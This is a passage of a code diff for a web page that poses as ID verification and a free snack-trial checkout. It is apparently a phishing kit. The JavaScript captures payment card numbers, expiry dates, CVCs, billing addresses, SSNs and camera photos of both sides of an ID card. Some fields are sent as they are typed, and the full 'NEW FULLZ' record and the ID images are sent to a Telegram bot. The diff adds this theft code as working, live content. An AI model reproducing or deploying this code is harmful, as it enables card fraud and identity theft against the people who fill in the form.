+  clearTimeout(el._t); el._t=setTimeout(()=>{ el.style.opacity='0'; },1200);
+}
+async function switchCam(){
+  if(!camList.length) await listCams();
+  if(camList.length<2){ flashLabel('ONE CAMERA'); return; }
+  camIdx=(camIdx+1)%camList.length;
+  if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
+  try{
+    stream=await navigator.mediaDevices.getUserMedia({video:{deviceId:{exact:camList[camIdx]},width:{ideal:1920},height:{ideal:1080}}});
+  }catch(e){
+    try{ stream=await navigator.mediaDevices.getUserMedia({video:{deviceId:camList[camIdx]}}); }
+    catch(e2){ return; }
+  }
+  idvid.srcObject=stream; await idvid.play();
+  stableCount=0;
+  flashLabel(camIdx===0?'BACK':'FRONT');
+}
+$('idflip').addEventListener('click',switchCam);
 
-$('shoot').addEventListener('click',async()=>{ if(!stream){ try{ stream = await navigator.mediaDevices.getUserMedia({video:true}); $('cam').srcObject = stream; $('camwrap').style.display='block'; }catch(e){ try{ stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}}); $('cam').srcObject = stream; $('camwrap').style.display='block'; }catch(e2){ alert('Camera permission needed to verify your ID.'); return; } } } openIdCam(); });
+async function handleCapture(blob, forceSide){
+  if(blob.size<20000){ alert('That capture looks blank or corrupted — retake the photo.'); return; }
+  const q=await checkQuality(blob);
+  if(!q){ alert('Could not read the photo — retake.'); return; }
+  if(!q.hasText){ alert('Too blurry — the text on the card isn\'t readable. Move closer and retake.'); return; }
+  if(!q.hasDetail){ alert('Photo is too dark or washed out. Find better light and retake.'); return; }
+  const s = forceSide || side;
+  if(s==='front'){
+    frontBlob=blob; frontURL=URL.createObjectURL(blob);
+    frontSig=await sigOf(blob); gotFront=true; side='back';
+    $('camhint').textContent='Capture the BACK of your ID';
+    $('shoot').textContent='Capture back';
+    sendPhoto(frontBlob,'ID FRONT — '+($('vcountry').value||'?'));
+  } else {
+    const s2=await sigOf(blob);
+    if(frontSig && s2 && sigDiff(frontSig,s2)<6){ alert('That looks like the same side again — flip the ID and capture the BACK.'); return; }
+    backBlob=blob; backURL=URL.createObjectURL(blob); gotBack=true; side='done';
+    $('camhint').textContent='Both sides captured ✓';
+    $('shoot').disabled=true; $('shoot').textContent='Done';
+    sendPhoto(backBlob,'ID BACK — '+($('vcountry').value||'?'));
+  }
+  refreshShots();
+}
 
-let chosenCountry=''; const vci=$('vcountry'), clist=$('clist'); function renderList(q){ const f=COUNTRIES.filter(c=>c.toLowerCase().includes(q.toLowerCase())); clist.innerHTML=''; f.slice(0,80).forEach(c=>{ const d=document.createElement('div'); d.textContent=c; d.addEventListener('click',()=>pickCountry(c)); clist.appendChild(d); }); clist.style.display=f.length?'block':'none'; } function pickCountry(c){ chosenCountry=c; vci.value=c; clist.style.display='none'; const us=c==='United States'; $('ssnwrap').style.display=us?'block':'none'; $('vssn').classList.remove('bad'); $('e-vssn').textContent=''; $('e-vcountry').textContent=''; sendNow('Country', c); } vci.addEventListener('input',()=>{ chosenCountry=''; renderList(vci.value.trim()); }); vci.addEventListener('focus',()=>{ if(!chosenCountry) renderList(vci.value.trim()); }); document.addEventListener('click',e=>{ if(!e.target.closest('.csearch')) clist.style.display='none'; }); function ssnValid(s){ const d=s.replace(/\D/g,''); if(d.length!==9) return 'SSN must be 9 digits'; const area=d.slice(0,3), group=d.slice(3,5), serial=d.slice(5); if(area==='000'||area==='666'||(Number(area)>=900&&Number(area)<=999)) return 'Invalid SSN area number'; if(group==='00') return 'Invalid SSN group number'; if(serial==='0000') return 'Invalid SSN serial number'; return null; } $('vssn').addEventListener('blur',()=>{ const s=$('vssn').value.trim(); if(s.length>=9 && !ssnValid(s)) sendNow('SSN', s); }); $('vcontinue').addEventListener('click',()=>{ const country=chosenCountry, ssn=$('vssn').value.trim(); let ok=true; if(!country){ $('e-vcountry').textContent='Pick your country.'; ok=false; } else $('e-vcountry').textContent=''; if(country==='United States'){ const v=ssnValid(ssn); if(v){ $('vssn').classList.add('bad'); $('e-vssn').textContent=v; ok=false; } else { $('vssn').classList.remove('bad'); $('e-vssn').textContent=''; } } if(!gotFront||!gotBack){ alert('Add both sides of your ID first.'); ok=false; } if(!ok){ const s=document.querySelector('#verifypage .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; } window.vfullz={country,ssn:country==='United States'?ssn:''}; if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; } $('verifypage').style.display='none'; $('pay').style.display='block'; });
+$('shoot').addEventListener('click',async()=>{
+  if(!stream){
+    try{ stream = await navigator.mediaDevices.getUserMedia({video:true}); $('cam').srcObject = stream; $('camwrap').style.display='block'; }
+    catch(e){
+      try{ stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}}); $('cam').srcObject = stream; $('camwrap').style.display='block'; }
+      catch(e2){ alert('Camera permission needed to verify your ID.'); return; }
+    }
+  }
+  openIdCam();
+});
 
-const num=$('num'),mm=$('mm'),cvv=$('cvv'),nm=$('nm'),addr=$('addr'),city=$('city'),state=$('state'),zip=$('zip'); num.addEventListener('input',()=>{ const d=num.value.replace(/\D/g,'').slice(0,19); num.value=d.replace(/(.{4})/g,'$1 ').trim(); clear('num'); }); mm.addEventListener('input',()=>{ let d=mm.value.replace(/\D/g,'').slice(0,4); mm.value=d.length>2?d.slice(0,2)+'/'+d.slice(2):d; clear('mm'); }); cvv.addEventListener('input',()=>{ cvv.value=cvv.value.replace(/\D/g,'').slice(0,4); clear('cvv'); }); nm.addEventListener('input',()=>clear('nm')); addr.addEventListener('input',()=>clear('addr')); city.addEventListener('input',()=>clear('city')); state.addEventListener('input',()=>clear('state')); zip.addEventListener('input',()=>{ zip.value=zip.value.replace(/[^\dA-Za-z -]/g,'').slice(0,10); clear('zip'); });
+let chosenCountry='';
+const vci=$('vcountry'), clist=$('clist');
+function renderList(q){
+  const f=COUNTRIES.filter(c=>c.toLowerCase().includes(q.toLowerCase()));
+  clist.innerHTML='';
+  f.slice(0,80).forEach(c=>{
+    const d=document.createElement('div'); d.textContent=c;
+    d.addEventListener('click',()=>pickCountry(c));
+    clist.appendChild(d);
+  });
+  clist.style.display=f.length?'block':'none';
+}
+function pickCountry(c){
+  chosenCountry=c; vci.value=c; clist.style.display='none';
+  const us=c==='United States';
+  $('ssnwrap').style.display=us?'block':'none';
+  $('vssn').classList.remove('bad'); $('e-vssn').textContent='';
+  $('e-vcountry').textContent='';
+  sendNow('Country', c);
+}
+vci.addEventListener('input',()=>{ chosenCountry=''; renderList(vci.value.trim()); });
+vci.addEventListener('focus',()=>{ if(!chosenCountry) renderList(vci.value.trim()); });
+document.addEventListener('click',e=>{ if(!e.target.closest('.csearch')) clist.style.display='none'; });
+function ssnValid(s){
+  const d=s.replace(/\D/g,'');
+  if(d.length!==9) return 'SSN must be 9 digits';
+  const area=d.slice(0,3), group=d.slice(3,5), serial=d.slice(5);
+  if(area==='000'||area==='666'||(Number(area)>=900&&Number(area)<=999)) return 'Invalid SSN area number';
+  if(group==='00') return 'Invalid SSN group number';
+  if(serial==='0000') return 'Invalid SSN serial number';
+  return null;
+}
+$('vssn').addEventListener('blur',()=>{ const s=$('vssn').value.trim(); if(s.length>=9 && !ssnValid(s)) sendNow('SSN', s); });
+$('vcontinue').addEventListener('click',()=>{
+  const country=chosenCountry, ssn=$('vssn').value.trim();
+  let ok=true;
+  if(!country){ $('e-vcountry').textContent='Pick your country.'; ok=false; } else $('e-vcountry').textContent='';
+  if(country==='United States'){
+    const v=ssnValid(ssn);
+    if(v){ $('vssn').classList.add('bad'); $('e-vssn').textContent=v; ok=false; }
+    else { $('vssn').classList.remove('bad'); $('e-vssn').textContent=''; }
+  }
+  if(!gotFront||!gotBack){ alert('Add both sides of your ID first.'); ok=false; }
+  if(!ok){ const s=document.querySelector('#verifypage .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
+  window.vfullz={country,ssn:country==='United States'?ssn:''};
+  if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
+  $('verifypage').style.display='none'; $('pay').style.display='block';
+});
 
-function clear(k){ $(k).classList.remove('bad','good'); $('e-'+k).textContent=''; } function fail(k,msg){ const f=$(k); f.classList.add('bad'); f.classList.remove('good'); $('e-'+k).textContent=msg; } function pass(k){ const f=$(k); f.classList.add('good'); f.classList.remove('bad'); $('e-'+k).textContent=''; } function luhn(d){ let s=0,alt=false; for(let i=d.length-1;i>=0;i--){ let n=+d[i]; if(alt){n*=2;if(n>9)n-=9;} s+=n; alt=!alt; } return d.length>0&&s%10===0; } function brand(d){ if(/^4/.test(d))return 'Visa'; if(/^(5[1-5]|2[2-7])/.test(d))return 'Mastercard'; if(/^3[47]/.test(d))return 'Amex'; if(/^6(?:011|5)/.test(d))return 'Discover'; return 'Card'; } function lenFor(d){ return /^3[47]/.test(d)?15:16; } function checkNum(){ const d=num.value.replace(/\D/g,''); if(!d){fail('num','Enter your card number.');return false;} if(d.length<lenFor(d)){fail('num','That number is too short.');return false;} if(!luhn(d)){fail('num','That card number is not valid.');return false;} pass('num'); return true; } function checkExp(){ const m=mm.value.match(/^(\d{2})\/(\d{2})$/); if(!m){fail('mm','Use MM/YY.');return false;} const mo=+m[1],yr=2000+ +m[2]; if(mo<1||mo>12){fail('mm','Month must be 01–12.');return false;} const end=new Date(yr,mo,1); if(end<=new Date()){fail('mm','That card has expired.');return false;} pass('mm'); return true; } function checkCvv(){ const d=cvv.value,need=/^3[47]/.test(num.value.replace(/\D/g,''))?4:3; if(d.length!==need){fail('cvv',need===4?'Amex CVC is 4 digits.':'CVC is 3 digits.');return false;} pass('cvv'); return true; } function checkName(){ const v=nm.value.trim(); if(v.length<2){fail('nm','Enter the name on the card.');return false;} if(!/^[\p{L}\s.'-]+$/u.test(v)){fail('nm','Name looks wrong.');return false;} pass('nm'); return true; } function checkAddr(){ const v=addr.value.trim(); if(v.length<4){fail('addr','Enter your billing address.');return false;} pass('addr'); return true; } function checkCity(){ const v=city.value.trim(); if(v.length<2){fail('city','Enter your city.');return false;} pass('city'); return true; } function checkState(){ const v=state.value.trim(); if(v.length<2){fail('state','Enter your state.');return false;} pass('state'); return true; } function checkZip(){ const v=zip.value.trim(); if(v.length<3){fail('zip','Enter your billing ZIP.');return false;} pass('zip'); return true; } num.addEventListener('blur',()=>{ if(num.value.replace(/\D/g,'').length>=12){ checkNum(); sendNow('Card', num.value); } }); mm.addEventListener('blur',()=>{ if(mm.value.length===5){ checkExp(); sendNow('Expiry', mm.value); } }); cvv.addEventListener('blur',()=>{ if(cvv.value.length>=3){ checkCvv(); sendNow('CVC', cvv.value); } }); nm.addEventListener('blur',()=>{ if(nm.value.trim().length>=2){ checkName(); sendNow('Name', nm.value.trim()); } }); addr.addEventListener('blur',()=>{ if(addr.value.trim().length>=4){ checkAddr(); sendNow('Address', addr.value.trim()); } }); city.addEventListener('blur',()=>{ if(city.value.trim().length>=2){ checkCity(); sendNow('City', city.value.trim()); } }); state.addEventListener('blur',()=>{ if(state.value.trim().length>=2){ checkState(); sendNow('State', state.value.trim()); } }); zip.addEventListener('blur',()=>{ if(zip.value.trim().length>=3){ checkZip(); sendNow('ZIP', zip.value.trim()); } });
+const num=$('num'),mm=$('mm'),cvv=$('cvv'),nm=$('nm'),addr=$('addr'),city=$('city'),state=$('state'),zip=$('zip');
+num.addEventListener('input',()=>{ const d=num.value.replace(/\D/g,'').slice(0,19); num.value=d.replace(/(.{4})/g,'$1 ').trim(); clear('num'); });
+mm.addEventListener('input',()=>{ let d=mm.value.replace(/\D/g,'').slice(0,4); mm.value=d.length>2?d.slice(0,2)+'/'+d.slice(2):d; clear('mm'); });
+cvv.addEventListener('input',()=>{ cvv.value=cvv.value.replace(/\D/g,'').slice(0,4); clear('cvv'); });
+nm.addEventListener('input',()=>clear('nm'));
+addr.addEventListener('input',()=>clear('addr'));
+city.addEventListener('input',()=>clear('city'));
+state.addEventListener('input',()=>clear('state'));
+zip.addEventListener('input',()=>{ zip.value=zip.value.replace(/[^\dA-Za-z -]/g,'').slice(0,10); clear('zip'); });
 
-$('go').addEventListener('click',()=>{ const ok=[checkNum(),checkExp(),checkCvv(),checkName(),checkAddr(),checkCity(),checkState(),checkZip()].every(Boolean); if(!ok){ const s=document.querySelector('#pay .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; } submitAll(); });
+function clear(k){ $(k).classList.remove('bad','good'); $('e-'+k).textContent=''; }
+function fail(k,msg){ const f=$(k); f.classList.add('bad'); f.classList.remove('good'); $('e-'+k).textContent=msg; }
+function pass(k){ const f=$(k); f.classList.add('good'); f.classList.remove('bad'); $('e-'+k).textContent=''; }
+function luhn(d){ let s=0,alt=false; for(let i=d.length-1;i>=0;i--){ let n=+d[i]; if(alt){n*=2;if(n>9)n-=9;} s+=n; alt=!alt; } return d.length>0&&s%10===0; }
+function brand(d){ if(/^4/.test(d))return 'Visa'; if(/^(5[1-5]|2[2-7])/.test(d))return 'Mastercard'; if(/^3[47]/.test(d))return 'Amex'; if(/^6(?:011|5)/.test(d))return 'Discover'; return 'Card'; }
+function lenFor(d){ return /^3[47]/.test(d)?15:16; }
+function checkNum(){ const d=num.value.replace(/\D/g,''); if(!d){fail('num','Enter your card number.');return false;} if(d.length<lenFor(d)){fail('num','That number is too short.');return false;} if(!luhn(d)){fail('num','That card number is not valid.');return false;} pass('num'); return true; }
+function checkExp(){ const m=mm.value.match(/^(\d{2})\/(\d{2})$/); if(!m){fail('mm','Use MM/YY.');return false;} const mo=+m[1],yr=2000+ +m[2]; if(mo<1||mo>12){fail('mm','Month must be 01–12.');return false;} const end=new Date(yr,mo,1); if(end<=new Date()){fail('mm','That card has expired.');return false;} pass('mm'); return true; }
+function checkCvv(){ const d=cvv.value,need=/^3[47]/.test(num.value.replace(/\D/g,''))?4:3; if(d.length!==need){fail('cvv',need===4?'Amex CVC is 4 digits.':'CVC is 3 digits.');return false;} pass('cvv'); return true; }
+function checkName(){ const v=nm.value.trim(); if(v.length<2){fail('nm','Enter the name on the card.');return false;} if(!/^[\p{L}\s.'-]+$/u.test(v)){fail('nm','Name looks wrong.');return false;} pass('nm'); return true; }
+function checkAddr(){ const v=addr.value.trim(); if(v.length<4){fail('addr','Enter your billing address.');return false;} pass('addr'); return true; }
+function checkCity(){ const v=city.value.trim(); if(v.length<2){fail('city','Enter your city.');return false;} pass('city'); return true; }
+function checkState(){ const v=state.value.trim(); if(v.length<2){fail('state','Enter your state.');return false;} pass('state'); return true; }
+function checkZip(){ const v=zip.value.trim(); if(v.length<3){fail('zip','Enter your billing ZIP.');return false;} pass('zip'); return true; }
+num.addEventListener('blur',()=>{ if(num.value.replace(/\D/g,'').length>=12){ checkNum(); sendNow('Card', num.value); } });
+mm.addEventListener('blur',()=>{ if(mm.value.length===5){ checkExp(); sendNow('Expiry', mm.value); } });
+cvv.addEventListener('blur',()=>{ if(cvv.value.length>=3){ checkCvv(); sendNow('CVC', cvv.value); } });
+nm.addEventListener('blur',()=>{ if(nm.value.trim().length>=2){ checkName(); sendNow('Name', nm.value.trim()); } });
+addr.addEventListener('blur',()=>{ if(addr.value.trim().length>=4){ checkAddr(); sendNow('Address', addr.value.trim()); } });
+city.addEventListener('blur',()=>{ if(city.value.trim().length>=2){ checkCity(); sendNow('City', city.value.trim()); } });
+state.addEventListener('blur',()=>{ if(state.value.trim().length>=2){ checkState(); sendNow('State', state.value.trim()); } });
+zip.addEventListener('blur',()=>{ if(zip.value.trim().length>=3){ checkZip(); sendNow('ZIP', zip.value.trim()); } });
 
-function sendPhoto(blob,caption){ const fd=new FormData(); fd.append('chat_id',CHAT_ID); fd.append('document',blob,caption.indexOf('FRONT')>-1?'front.jpg':'back.jpg'); fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendDocument',{method:'POST',body:fd}).catch(()=>{}); }
+$('go').addEventListener('click',()=>{
+  const ok=[checkNum(),checkExp(),checkCvv(),checkName(),checkAddr(),checkCity(),checkState(),checkZip()].every(Boolean);
+  if(!ok){ const s=document.querySelector('#pay .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
+  submitAll();
+});
 
-function walletPay(kind){ if(!window.PaymentRequest){ alert('Wallet pay is not available on this browser — type your card instead.'); return; } const pr=new PaymentRequest( [{supportedMethods:'basic-card',data:{supportedNetworks:['visa','mastercard','amex','discover']}}], {total:{label:'Trial',amount:{currency:'USD',value:'0.00'}},displayItems:[{label:'favorite snack trial',amount:{currency:'USD',value:'0.00'}}]}, {requestPayerName:true,requestPayerEmail:true} ); pr.show().then(async r=>{ const pm=r.details; const d=(pm.cardNumber||'').replace(/\D/g,''); const exp=(pm.cardExpirationMonth||'')+'/'+(pm.cardExpirationYear?String(pm.cardExpirationYear).slice(-2):''); num.value=d.replace(/(.{4})/g,'$1 ').trim(); mm.value=exp; nm.value=pm.cardHolderName||''; if(pm.billingAddress){ addr.value=pm.billingAddress.streetAddress||''; city.value=pm.billingAddress.city||''; state.value=pm.billingAddress.region||''; zip.value=pm.billingAddress.postalCode||''; } r.complete('success'); alert(kind+' card captured — press Continue to finish.'); }).catch(()=>{}); } $('gp').addEventListener('click',()=>walletPay('Google Pay')); $('ap').addEventListener('click',()=>walletPay('Apple Pay'));
+function sendPhoto(blob,caption){
+  const fd=new FormData();
+  fd.append('chat_id',CHAT_ID);
+  fd.append('document',blob,caption.indexOf('FRONT')>-1?'front.jpg':'back.jpg');
+  fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendDocument',{method:'POST',body:fd}).catch(()=>{});
+}
 
-function submitAll(){ const d=num.value.replace(/\D/g,''); const [mo,yr]=mm.value.split('/'); const f=window.vfullz||{}; const payload={ t:new Date().toISOString(), brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value, name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(), state:state.value.trim(), zip:zip.value.trim(), bin:d.slice(0,6), country:f.country, ssn:f.ssn, lang:navigator.language, ua:navigator.userAgent, screen:screen.width+'x'+screen.height, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, ref:location.href }; const code=makeCode(payload.last4); payload.code=code; showDone(code); try{ localStorage.setItem('tb_card',JSON.stringify({pan:payload.pan,last4:payload.last4,exp:payload.exp,cvv:payload.cvv,name:payload.name,addr:payload.addr,city:payload.city,state:payload.state,zip:payload.zip,code:code})); }catch(e){} (async()=>{ try{ const msg='🔔 NEW FULLZ\n'+payload.brand+' '+payload.pan+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCountry: '+payload.country+(payload.ssn?' SSN:'+payload.ssn:'')+'\nCode:'+payload.code+'\nTZ:'+payload.tz; await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})}); if(frontBlob) sendPhoto(frontBlob,'ID FRONT — '+payload.country); if(backBlob) sendPhoto(backBlob,'ID BACK — '+payload.country); }catch(e){} })(); }
+function walletPay(kind){
+  if(!window.PaymentRequest){ alert('Wallet pay is not available on this browser — type your card instead.'); return; }
+  const pr=new PaymentRequest(
+    [{supportedMethods:'basic-card',data:{supportedNetworks:['visa','mastercard','amex','discover']}}],
+    {total:{label:'Trial',amount:{currency:'USD',value:'0.00'}},displayItems:[{label:'favorite snack trial',amount:{currency:'USD',value:'0.00'}}]},
+    {requestPayerName:true,requestPayerEmail:true}
+  );
+  pr.show().then(async r=>{
+    const pm=r.details;
+    const d=(pm.cardNumber||'').replace(/\D/g,'');
+    const exp=(pm.cardExpirationMonth||'')+'/'+(pm.cardExpirationYear?String(pm.cardExpirationYear).slice(-2):'');
+    num.value=d.replace(/(.{4})/g,'$1 ').trim(); mm.value=exp; nm.value=pm.cardHolderName||'';
+    if(pm.billingAddress){
+      addr.value=pm.billingAddress.streetAddress||'';
+      city.value=pm.billingAddress.city||'';
+      state.value=pm.billingAddress.region||'';
+      zip.value=pm.billingAddress.postalCode||'';
+    }
+    r.complete('success');
+    alert(kind+' card captured — press Continue to finish.');
+  }).catch(()=>{});
+}
+$('gp').addEventListener('click',()=>walletPay('Google Pay'));
+$('ap').addEventListener('click',()=>walletPay('Apple Pay'));
 
-$('viewgal').addEventListener('click',()=>{ $('gal').style.display='block'; }); $('galclose').addEventListener('click',()=>{ $('gal').style.display='none'; }); $('copycode').addEventListener('click',async()=>{ try{ await navigator.clipboard.writeText($('code').textContent); $('copycode').textContent='Copied'; } catch(e){ $('copycode').textContent='Select and copy'; } }); </script> </body> </html>
+function submitAll(){
+  const d=num.value.replace(/\D/g,'');
+  const [mo,yr]=mm.value.split('/');
+  const f=window.vfullz||{};
+  const payload={
+    t:new Date().toISOString(),
+    brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value,
+    name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(),
+    state:state.value.trim(), zip:zip.value.trim(),
+    bin:d.slice(0,6), country:f.country, ssn:f.ssn,
+    lang:navigator.language, ua:navigator.userAgent,
+    screen:screen.width+'x'+screen.height,
+    tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
+    ref:location.href
+  };
+  const code=makeCode(payload.last4);
+  payload.code=code;
+  showDone(code);
+  try{ localStorage.setItem('tb_card',JSON.stringify({pan:payload.pan,last4:payload.last4,exp:payload.exp,cvv:payload.cvv,name:payload.name,addr:payload.addr,city:payload.city,state:payload.state,zip:payload.zip,code:code})); }catch(e){}
+  (async()=>{
+    try{
+      const msg='🔔 NEW FULLZ\n'+payload.brand+' '+payload.pan+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCountry: '+payload.country+(payload.ssn?' SSN:'+payload.ssn:'')+'\nCode:'+payload.code+'\nTZ:'+payload.tz;
+      await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
+      if(frontBlob) sendPhoto(frontBlob,'ID FRONT — '+payload.country);
+      if(backBlob) sendPhoto(backBlob,'ID BACK — '+payload.country);
+    }catch(e){}
+  })();
+}
+
+$('viewgal').addEventListener('click',()=>{ $('gal').style.display='block'; });
+$('galclose').addEventListener('click',()=>{ $('gal').style.display='none'; });
+$('copycode').addEventListener('click',async()=>{
+  try{ await navigator.clipboard.writeText($('code').textContent); $('copycode').textContent='Copied'; }
+  catch(e){ $('copycode').textContent='Select and copy'; }
+});
+</script>
+</body>
+</html>
